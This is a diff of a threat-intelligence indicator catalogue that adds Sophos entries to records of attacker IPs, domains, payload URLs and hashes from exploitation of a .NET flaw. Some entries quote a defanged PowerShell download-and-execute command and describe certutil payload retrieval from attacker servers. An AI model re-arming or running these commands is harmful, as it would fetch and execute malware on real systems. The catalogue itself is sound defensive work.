+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: other; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given), one of 16 addresses listed together. Rapid7 lists the same 16 addresses (its 2026-12-09 list); Sophos's 16 match it exactly, including 67.220.7[.]79, which Rapid7 corrected to 67.220.72[.]79 on 2026-12-11. Our reading: Sophos very likely copied Rapid7's list, so this is not independent corroboration of Rapid7. Sophos gives no role for it; Rapid7 lists it under "Threat actor source IP addresses" (our reading: an exploit source). Hosting not stated.; CONFLICT: Rapid7 withdrew this address on 2026-12-11 as a typo for 67.220.72[.]79; Sophos still lists it, very likely copied from Rapid7's uncorrected list (our reading); SAME-EVENT?: Rapid7 (very likely a copy of Rapid7's 2026-12-09 list, our reading, so the same sightings)
 
 ### `67.220.72[.]79`
 
@@ -255,31 +298,36 @@ type: ipv4 · ⚠ Do not block
 
 type: ipv4 · ⚠ Do not block
 
-- [Rapid7](https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/); first reported 2026-12-09; report date 2026-12-11; roles: exploit_source; first-hand, confidence medium; Rapid7 IOC list, under "Threat actor source IP addresses" (vantage not stated; our reading: sources of exploit requests in Rapid7 customer environments). Rapid7 does not say what each address sent or whether it delivered a payload. Hosting not stated.
+- [Rapid7](https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/); first reported 2026-12-09; report date 2026-12-11; roles: exploit_source; first-hand, confidence medium; Rapid7 IOC list, under "Threat actor source IP addresses" (vantage not stated; our reading: sources of exploit requests in Rapid7 customer environments). Rapid7 does not say what each address sent or whether it delivered a payload. Hosting not stated.; SAME-EVENT?: Sophos (Sophos's IOC CSV of 2026-12-11 lists the same value with no date or activity, very likely copied from this list, our reading)
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: other; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given), one of 16 addresses listed together. Rapid7 lists the same 16 addresses (its 2026-12-09 list); Sophos's 16 match it exactly, including 67.220.7[.]79, which Rapid7 corrected to 67.220.72[.]79 on 2026-12-11. Our reading: Sophos very likely copied Rapid7's list, so this is not independent corroboration of Rapid7. Sophos gives no role for it; Rapid7 lists it under "Threat actor source IP addresses" (our reading: an exploit source). Hosting not stated.; SAME-EVENT?: Rapid7 (very likely a copy of Rapid7's 2026-12-09 list, our reading, so the same sightings)
 
 ### `67.220.85[.]202`
 
 type: ipv4 · ⚠ Do not block
 
-- [Rapid7](https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/); first reported 2026-12-09; report date 2026-12-11; roles: exploit_source; first-hand, confidence medium; Rapid7 IOC list, under "Threat actor source IP addresses" (vantage not stated; our reading: sources of exploit requests in Rapid7 customer environments). Rapid7 does not say what each address sent or whether it delivered a payload. Hosting not stated.
+- [Rapid7](https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/); first reported 2026-12-09; report date 2026-12-11; roles: exploit_source; first-hand, confidence medium; Rapid7 IOC list, under "Threat actor source IP addresses" (vantage not stated; our reading: sources of exploit requests in Rapid7 customer environments). Rapid7 does not say what each address sent or whether it delivered a payload. Hosting not stated.; SAME-EVENT?: Sophos (Sophos's IOC CSV of 2026-12-11 lists the same value with no date or activity, very likely copied from this list, our reading)
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: other; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given), one of 16 addresses listed together. Rapid7 lists the same 16 addresses (its 2026-12-09 list); Sophos's 16 match it exactly, including 67.220.7[.]79, which Rapid7 corrected to 67.220.72[.]79 on 2026-12-11. Our reading: Sophos very likely copied Rapid7's list, so this is not independent corroboration of Rapid7. Sophos gives no role for it; Rapid7 lists it under "Threat actor source IP addresses" (our reading: an exploit source). Hosting not stated.; SAME-EVENT?: Rapid7 (very likely a copy of Rapid7's 2026-12-09 list, our reading, so the same sightings)
 
 ### `68.164.5[.]119`
 
 type: ipv4 · ⚠ Do not block
 
-- [Rapid7](https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/); first reported 2026-12-09; report date 2026-12-11; roles: exploit_source; first-hand, confidence medium; Rapid7 IOC list, under "Threat actor source IP addresses" (vantage not stated; our reading: sources of exploit requests in Rapid7 customer environments). Rapid7 does not say what each address sent or whether it delivered a payload. Hosting not stated.
+- [Rapid7](https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/); first reported 2026-12-09; report date 2026-12-11; roles: exploit_source; first-hand, confidence medium; Rapid7 IOC list, under "Threat actor source IP addresses" (vantage not stated; our reading: sources of exploit requests in Rapid7 customer environments). Rapid7 does not say what each address sent or whether it delivered a payload. Hosting not stated.; SAME-EVENT?: Sophos (Sophos's IOC CSV of 2026-12-11 lists the same value with no date or activity, very likely copied from this list, our reading)
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: other; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given), one of 16 addresses listed together. Rapid7 lists the same 16 addresses (its 2026-12-09 list); Sophos's 16 match it exactly, including 67.220.7[.]79, which Rapid7 corrected to 67.220.72[.]79 on 2026-12-11. Our reading: Sophos very likely copied Rapid7's list, so this is not independent corroboration of Rapid7. Sophos gives no role for it; Rapid7 lists it under "Threat actor source IP addresses" (our reading: an exploit source). Hosting not stated.; SAME-EVENT?: Rapid7 (very likely a copy of Rapid7's 2026-12-09 list, our reading, so the same sightings)
 
 ### `68.168.29[.]21`
 
 type: ipv4 · ⚠ Do not block
 
-- [Rapid7](https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/); first reported 2026-12-09; report date 2026-12-11; roles: exploit_source; first-hand, confidence medium; Rapid7 IOC list, under "Threat actor source IP addresses" (vantage not stated; our reading: sources of exploit requests in Rapid7 customer environments). Rapid7 does not say what each address sent or whether it delivered a payload. Hosting not stated.
+- [Rapid7](https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/); first reported 2026-12-09; report date 2026-12-11; roles: exploit_source; first-hand, confidence medium; Rapid7 IOC list, under "Threat actor source IP addresses" (vantage not stated; our reading: sources of exploit requests in Rapid7 customer environments). Rapid7 does not say what each address sent or whether it delivered a payload. Hosting not stated.; SAME-EVENT?: Sophos (Sophos's IOC CSV of 2026-12-11 lists the same value with no date or activity, very likely copied from this list, our reading)
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: other; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given), one of 16 addresses listed together. Rapid7 lists the same 16 addresses (its 2026-12-09 list); Sophos's 16 match it exactly, including 67.220.7[.]79, which Rapid7 corrected to 67.220.72[.]79 on 2026-12-11. Our reading: Sophos very likely copied Rapid7's list, so this is not independent corroboration of Rapid7. Sophos gives no role for it; Rapid7 lists it under "Threat actor source IP addresses" (our reading: an exploit source). Hosting not stated.; SAME-EVENT?: Rapid7 (very likely a copy of Rapid7's 2026-12-09 list, our reading, so the same sightings)
 
 ### `68.168.29[.]23`
 
 type: ipv4 · ⚠ Do not block
 
-- [Rapid7](https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/); first reported 2026-12-09; report date 2026-12-11; roles: exploit_source; first-hand, confidence medium; Rapid7 IOC list, under "Threat actor source IP addresses" (vantage not stated; our reading: sources of exploit requests in Rapid7 customer environments). Rapid7 does not say what each address sent or whether it delivered a payload. Hosting not stated.
+- [Rapid7](https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/); first reported 2026-12-09; report date 2026-12-11; roles: exploit_source; first-hand, confidence medium; Rapid7 IOC list, under "Threat actor source IP addresses" (vantage not stated; our reading: sources of exploit requests in Rapid7 customer environments). Rapid7 does not say what each address sent or whether it delivered a payload. Hosting not stated.; SAME-EVENT?: Sophos (Sophos's IOC CSV of 2026-12-11 lists the same value with no date or activity, very likely copied from this list, our reading)
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: other; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given), one of 16 addresses listed together. Rapid7 lists the same 16 addresses (its 2026-12-09 list); Sophos's 16 match it exactly, including 67.220.7[.]79, which Rapid7 corrected to 67.220.72[.]79 on 2026-12-11. Our reading: Sophos very likely copied Rapid7's list, so this is not independent corroboration of Rapid7. Sophos gives no role for it; Rapid7 lists it under "Threat actor source IP addresses" (our reading: an exploit source). Hosting not stated.; SAME-EVENT?: Rapid7 (very likely a copy of Rapid7's 2026-12-09 list, our reading, so the same sightings)
 
 ### `85.155.14[.]17`
 
@@ -300,6 +348,7 @@ type: ipv4 · ⚠ Do not block
 type: domain
 
 - [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: payload_host; first-hand, confidence medium; Field Effect (victim telemetry, Variant E, one server): download host of a PowerShell script that `cmd.exe` ran under `w3wp.exe`. A nip[.]io wildcard-DNS name that resolves to the address in its label, 179.43.175[.]22 (our note): block the full hostname, not `nip[.]io`.
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: payload_host; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10) (no note; typed `url` without a scheme): download host of Field Effect's Variant E (one server). A nip[.]io wildcard-DNS name that resolves to 179.43.175[.]22 (our note): block the full hostname, not `nip[.]io`.
 
 ### `888317[.]xyz`
 
@@ -321,11 +370,23 @@ type: domain
 
 - [Lupovis (via r3nzsec)](https://www.lupovis.io/blog/nemesiis-sorry-ransomware-loader); first reported 2026-12-13; report date 2026-12-13; roles: other; relayed, confidence medium; Lupovis lists it among the indicators of researcher r3nzsec's Exchange trap case and never saw it itself; Lupovis gives no role (hence `other`), activity or date: attacker-run infrastructure in that case is our reading, which is why it is `safe_to_block` yes.
 
+### `einsteineducationecosystem[.]com`
+
+type: domain
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: c2; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11) (vantage not stated): "found in" `sspicli.dll` (`b904104a…`). Sophos gives no role; our reading: a C2 domain in the sample. Whether it is attacker-registered or a compromised site is not stated.
+
 ### `filebin[.]net`
 
 type: domain · ⚠ Do not block
 
 - [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: payload_host; first-hand, confidence low; Field Effect (victim telemetry): public file-sharing service that hosted the `nemesiis2026` scripts; Field Effect advises alerting on unexpected requests from IIS servers to it. A shared platform, so generic; part of the C-07 activity, left untagged.
+
+### `fusioneconomynow[.]com`
+
+type: domain
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: c2; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11) (vantage not stated): "found in" `sspicli.dll` (`b904104a…`). Sophos gives no role; our reading: a C2 domain in the sample. Whether it is attacker-registered or a compromised site is not stated.
 
 ### `google[.]com`
 
@@ -338,6 +399,7 @@ type: domain · ⚠ Do not block
 type: domain · ⚠ Do not block
 
 - [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: mining_pool; first-hand, confidence low; Field Effect (sample analysis): MoneroOcean mining pool address, port 443, embedded in `nw.exe`. A public pool, not attacker infrastructure; part of the C-05 activity, left untagged because it is generic.
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: mining_pool; first-hand, confidence low; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): MoneroOcean mining pool. A public pool, not attacker infrastructure; Field Effect found it in the C-05 payload, left untagged because it is generic.
 
 ### `kaquanhao[.]oss-cn-hongkong[.]aliyuncs[.]com`
 
@@ -345,6 +407,7 @@ type: domain · clusters: [C-04](clusters/C-04-nukerat-oss-bucket.md) (medium)
 
 - [Field Effect (via researchers)](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-09; report date 2026-12-11; roles: payload_host; relayed, confidence medium; Field Effect relays unnamed researchers (vantage not stated): NukeRAT download host; Field Effect advises looking for outbound connections to it from `w3wp.exe`. Matches Huntress's report (our reading). An attacker-unique bucket on a shared platform: block the full hostname, not `aliyuncs[.]com`.; SAME-EVENT?: Huntress (Field Effect's relay matches Huntress's report; very likely the same incident, not a second one)
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-09; report date 2026-12-12; roles: payload_host; first-hand, confidence high; Huntress (victim telemetry, several incidents): Alibaba Cloud OSS bucket host that delivered the open-source NukeRAT red-team C2 framework. An attacker-unique bucket on a shared platform: block the full hostname, not `aliyuncs[.]com`.; SAME-EVENT?: Field Effect (via researchers) (Field Effect relays unnamed researchers in wording that matches this report; very likely the same incident, not a second one)
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: payload_host; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): the Alibaba Cloud OSS bucket that Huntress saw deliver NukeRAT (C-04). An attacker-unique bucket on a shared platform: block the full hostname, not `aliyuncs[.]com`.
 
 ### `td-pool-01[.]f1push-eino[.]workers[.]dev`
 
@@ -361,23 +424,85 @@ type: domain · ⚠ Do not block
 
 ## url
 
-### `hxxp://132.243.175[.]158:8008/FinalNimAgent.exe`
+### `hxxp://103.142.212[.]35/up.bin`
 
 type: url
 
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): served `up.bin`, also seen as `Privcalc.dll`; the CSV gives two SHA-1 hashes for it (`65265c8a…`, added 2026-12-10; `5865b211…`, added 2026-12-11). Hosting not stated.
+
+### `hxxp://103.163.66[.]187/static/a8f3c2.txt`
+
+type: url
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): served `a8f3c2.txt` (SHA-1 `dbb03a83…`). Hosting not stated.
+
+### `hxxp://117.238.234[.]161/healthcheck.exe`
+
+type: url
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): served `healthcheck.exe` (SHA-1 `a639d5c8…`). Hosting not stated.
+
+### `hxxp://130.12.182[.]25:8080/winhost.exe`
+
+type: url
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): served `winhost.exe`, which a later note calls "Monero miner related" (SHA-256 `b97191ad…`, SHA-1 `4f4ee9a8…`; the CSV does not say whether they are one file). Hosting not stated.
+
+### `hxxp://130.94.109[.]54/i.ps1`
+
+type: url
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10): "Referenced by x.ps1" from the same host; served `i.ps1` (SHA-1 `af94eefb…`). Hosting not stated.
+
+### `hxxp://130.94.109[.]54/x.ps1`
+
+type: url
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): served `x.ps1` (SHA-1 `71c77b71…`), which references `i.ps1` on the same host. Hosting not stated.
+
+### `hxxp://130.94.92[.]168:18080/GodPotato-NET4.exe`
+
+type: url
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): served the public GodPotato privilege-escalation tool (SHA-1 `c0408da5…`). The tool is public, but this server is not (hosting not stated).
+
+### `hxxp://132.243.175[.]146/hh.exe`
+
+type: url
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): served `hh.exe` (SHA-1 `ed639ed4…`). The host is 12 addresses from the C-07 payload server 132.243.175[.]158; nothing else ties them (our note). Hosting not stated.
+
+### `hxxp://132.243.175[.]158:8008/FinalNimAgent.exe`
+
+type: url · clusters: [C-07](clusters/C-07-nemesiis-end-toolset.md) (medium)
+
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: download_url; first-hand, confidence medium; Huntress IOC table and CSV (vantage not stated): served `FinalNimAgent.exe` (SHA-256 7ae476e5512cfc5a1b8e43047ffd4e9d04b0e5d4ba80db5e1c0f3c99f655ebfe); Huntress gives no further description.
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos (customer telemetry; report text and IOC CSV, row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given)): the most common payload command used `certutil` to retrieve `finalnimagent.exe` from 132.243.175[.]158:8008, save it as `iis2.exe` and run it at once; Sophos also saw `certutil` or `curl` save it as `iis2.exe` without running it; each command wrote output and errors to files named `o` and `e` in the temporary folder and appended `nemesiis-end` to the output file (the C-07 output wrapper). The CSV spells the path `FinalNimAgent.exe`, the text `finalnimagent.exe`.
+
+### `hxxp://132.243.175[.]158:8008/filebase64`
+
+type: url · clusters: [C-07](clusters/C-07-nemesiis-end-toolset.md) (medium)
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given). Our reading: the Base64-encoded file that, per the report text, another `certutil` command retrieved from 132.243.175[.]158:8008, decoded to `conhost.exe` and ran, then deleted the encoded file.
 
 ### `hxxp://134.255.225[.]217:8082/get/IQUdpHFmpA/tesst.json`
 
 type: url · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (low)
 
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: download_url; first-hand, confidence medium; Huntress IOC table and CSV (vantage not stated): served `tesst.json` (SHA-256 0d3f761873a729132988c52770e8aa379724e582bf37fc917c07e05bed1a7fa3), the miner configuration that the batch script `f` installs.
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): Huntress lists this URL serving the `tesst.json` miner configuration (C-06, possibly related).
 
 ### `hxxp://134.255.225[.]217:8082/get/uicaNWXeUJ/netsrv.exe`
 
 type: url · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (low)
 
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: download_url; first-hand, confidence medium; Huntress IOC table and CSV (vantage not stated): served `netsrv.exe` (SHA-256 30f1d6969e87afd2412be26dcd1bf2327345a76f718c40bddd5691f6123d28a2); Huntress says the batch script `f` installs the `netsrv` miner.
+
+### `hxxp://140.235.39[.]236/u`
+
+type: url
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): served a file `u`; the CSV gives three SHA-1 hashes for it (`51dac89e…`, added 2026-12-10; `9a9ed387…` and `84f00754…`, added 2026-12-11). Hosting not stated.
 
 ### `hxxp://143.198.171[.]155/hello.png`
 
@@ -397,6 +522,7 @@ type: url · clusters: [C-05](clusters/C-05-tdgate-rust-tunnel-miner.md) (high)
 
 - [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Field Effect (analysis of the retrieved script `x`, Variant D): second stage that `x` fetches with `Invoke-WebRequest`, falling back to `certutil.exe`, and saves as `svchost.exe` in the temporary directory.
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: download_url; first-hand, confidence medium; Huntress IOC table and CSV (vantage not stated): URL embedded in the script `x`.
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): listed twice (added 2026-12-10, again 2026-12-11), no description. The TDGate payload `x` fetches in Field Effect's and Huntress's reporting (C-05).
 
 ### `hxxp://149.104.111[.]71/x`
 
@@ -404,6 +530,25 @@ type: url · clusters: [C-05](clusters/C-05-tdgate-rust-tunnel-miner.md) (high)
 
 - [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-09; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Field Effect (victim telemetry, Variant D): script that `w3wp.exe` downloads with `Invoke-RestMethod` and runs in memory with `Invoke-Expression`, started directly with no `cmd.exe` in between; the command builds the URL with PowerShell's format operator (`'http:{0}{0}149.104.111[.]71{0}x'-f[char]47`), which keeps literal slashes out of the request.
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: download_url; first-hand, confidence medium; Huntress IOC table and CSV (vantage not stated): served the script `x` (SHA-256 92e0ef107b8f1091b57d552075417d246cb2ece5abef48c85da58d63c4bb7bbd), which downloads `nw.exe`.
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10): listed with no note. The TDGate loader script that Field Effect and Huntress report on this server (C-05). The CSV also lists the PowerShell command `iex(irm('http:{0}{0}149.104.111[.]71{0}x'-f[char]47))`, Field Effect's Variant D command.
+
+### `hxxp://149.104.111[.]81/nw.exe`
+
+type: url
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10): note "Staging payload" (vantage not stated). Same file name as C-05's TDGate payload on 149.104.111[.]71, ten addresses away; no hash, so the tie is a generic name and a neighbouring address, which is not an overlap under our cluster rules; unclustered. Hosting not stated.
+
+### `hxxp://149.104.111[.]81/nw2.exe`
+
+type: url
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): no description; same host as the `nw.exe` "Staging payload" (unclustered). Hosting not stated.
+
+### `hxxp://149.104.83[.]63/x.ps1`
+
+type: url
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): served `x.ps1` (SHA-1 `afd1e47c…`). Hosting not stated.
 
 ### `hxxp://149.56.17[.]168:8384/t/9bafd61523102b2ea0501f3a7b56f53a547aecbee3e5d180aaa85c265ae9aef5/Administrator_svc.ps1`
 
@@ -423,11 +568,54 @@ type: url
 
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: download_url; first-hand, confidence medium; Huntress IOC table and CSV (vantage not stated): served `recovery-stage.ps1` (SHA-256 1a7e72ba208a6bf250530ff5b7796fda7aa23fb7db9ddcde0f894675b48529c0).
 
+### `hxxp://151.243.18[.]14:8000/svchoost.exe`
+
+type: url
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): served `svchoost.exe` (SHA-1 `b23f94ff…`), a misspelling of `svchost.exe`. Hosting not stated.
+
+### `hxxp://167.172.148[.]209:80/7d7f94ffc8.ps1`
+
+type: url
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): served `7d7f94ffc8.ps1` (SHA-1 `7552f7aa…`). Spelled with the explicit port `:80`. Hosting not stated.
+
+### `hxxp://180.71.194[.]241:1999/s`
+
+type: url · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (medium)
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): no description. The C-06 payload server; port and path as Field Effect relays from Arctic Wolf and Elastic (`/s` on ports 4999, 5999 and 9999), or Field Effect's decimal-address download port (1999).
+
 ### `hxxp://180.71.194[.]241:4999/s`
 
 type: url · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (medium)
 
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: download_url; first-hand, confidence medium; Huntress IOC table and CSV (vantage not stated): served the batch script `f` (SHA-256 3759c83512fb5e5012177285393a5ddcc3b221ca426373da997d5dd7dc029adb).
